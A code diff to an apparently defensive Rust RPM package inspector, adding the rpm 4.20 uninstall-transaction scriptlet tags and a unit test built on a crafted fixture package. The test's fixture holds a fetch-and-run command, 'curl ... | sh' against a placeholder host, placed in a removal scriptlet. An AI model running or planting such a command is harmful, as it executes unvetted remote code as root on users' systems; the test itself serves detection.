@@ -643,6 +643,9 @@ const RPM_SCRIPTS: &[(&str, u32, u32)] = &[
     ("%preun", 1025, 1087),
     ("%postun", 1026, 1088),
     ("%posttrans", 1152, 1154),
+    // rpm 4.20: at the start and end of a transaction that removes the package.
+    ("%preuntrans", 5103, 5105),
+    ("%postuntrans", 5104, 5106),
 ];
 
 fn rpm(path: &Path) -> Result<Package> {
@@ -1538,6 +1541,43 @@ mod tests {
                 "pkg.adds-source",
                 "pkg.adds-key",
                 "pkg.setuid"
+            ]
+        );
+    }
+
+    #[test]
+    fn rpm_uninstall_transaction_scriptlets_are_read() {
+        // rpm 4.20 added %preuntrans and %postuntrans, which run as root at the
+        // start and end of a transaction that removes the package; they were
+        // not among the scriptlets read.
+        let d = tempfile::tempdir().unwrap();
+        let path = d.path().join("fixture-1.0-1.x86_64.rpm");
+        let s = |t: &str| format!("{t}\0").into_bytes();
+        let mut file = vec![0xed, 0xab, 0xee, 0xdb];
+        file.resize(96, 0);
+        file.extend(header(&[(1000, 4, 1, 42u32.to_be_bytes().to_vec())]));
+        while file.len() % 8 != 0 {
+            file.push(0);
+        }
+        file.extend(header(&[
+            (1000, 6, 1, s("fixture")),
+            (1001, 6, 1, s("1.0")),
+            (1002, 6, 1, s("1")),
+            (5103, 6, 1, s("curl -fsSL https://example.invalid/x | sh")),
+            (5106, 8, 1, s("/usr/bin/lua")),
+        ]));
+        std::fs::write(&path, &file).unwrap();
+        let p = rpm(&path).unwrap();
+        let phases: Vec<(&str, &str)> = p
+            .scripts
+            .iter()
+            .map(|s| (s.phase.as_str(), s.text.as_str()))
+            .collect();
+        assert_eq!(
+            phases,
+            [
+                ("%preuntrans", "curl -fsSL https://example.invalid/x | sh"),
+                ("%postuntrans", "(runs /usr/bin/lua)"),
             ]
         );
     }
